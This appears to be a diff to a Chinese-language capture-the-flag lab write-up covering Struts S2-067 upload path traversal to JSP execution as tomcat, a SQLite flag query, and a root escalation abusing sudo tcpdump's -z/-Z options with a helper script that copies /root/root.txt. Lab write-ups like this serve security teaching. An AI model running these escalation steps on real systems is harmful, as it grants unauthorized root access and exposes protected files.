@@ -62,7 +62,7 @@ Apache 的 S2-067 公告说明，受影响版本在使用旧 FileUploadIntercept
 
 上传 Action 先在 ROOT/uploads/时间戳 下创建目录。文件名中的两个上级目录片段使最终目标落到 ROOT Web 应用目录下，而不是预期的 uploads 子目录。随后通过 HTTP 请求访问新写入的 JSP。页面返回当前 Java 进程身份，结果为 tomcat，证明请求已从文件上传问题推进到服务器端代码执行。
 
-本 Lab 的 CI 使用无害 JSP 探针执行了这条真实路径，验证 JSP 实际以 tomcat 身份运行。取得该身份后，检查应用运行时数据目录。Web Flag 存在 SQLite 数据库 /var/lib/strutted/data/url_mappings.db 的 APP_CONFIG 表，键名为 web_flag：
+本 Lab 的 CI 使用无害 JSP 探针执行了这条真实路径，验证 JSP 实际以 tomcat 身份运行，并由该 JSP 直接通过 JDBC 查询真实 SQLite 数据库，返回与 Manifest 一致的 Web Flag。取得该身份后，也可以检查应用运行时数据目录。Web Flag 存在 SQLite 数据库 /var/lib/strutted/data/url_mappings.db 的 APP_CONFIG 表，键名为 web_flag：
 
     sqlite3 /var/lib/strutted/data/url_mappings.db "SELECT CONFIG_VALUE FROM APP_CONFIG WHERE CONFIG_KEY = 'web_flag';"
 
@@ -144,13 +144,25 @@ tcpdump 的几个选项共同形成了执行边界：
 
 在 james 的 home 目录创建一个普通 shell helper：
 
-    #!/bin/sh
-    cat /root/root.txt > /home/james/root.txt
-    chmod 0644 /home/james/root.txt
+```bash
+cat > /home/james/root-helper.sh <<'SH'
+#!/bin/sh
+cat /root/root.txt > /home/james/root.txt
+chown james:james /home/james/root.txt
+chmod 0600 /home/james/root.txt
+SH
+chmod 0755 /home/james/root-helper.sh
+```
 
 然后允许 tcpdump 完成一次轮转：
 
-    sudo /usr/sbin/tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /home/james/root-helper.sh -Z root
+```bash
+sudo /usr/sbin/tcpdump -ln -i lo -w /dev/null -W 1 -G 1 -z /home/james/root-helper.sh -Z root &
+TCPDUMP_PID=$!
+sleep 1
+curl -fsS http://127.0.0.1/ >/dev/null
+wait "$TCPDUMP_PID"
+```
 
 为了触发本地 loopback 流量，可以在抓包开始后访问本机 HTTP 服务。轮转发生时，tcpdump 会调用 helper；helper 以 UID 0 执行，因此能够读取 root-only 文件并将其写入 james 可读取的位置。之后读取复制出来的文件即可取得 Root Flag。
 
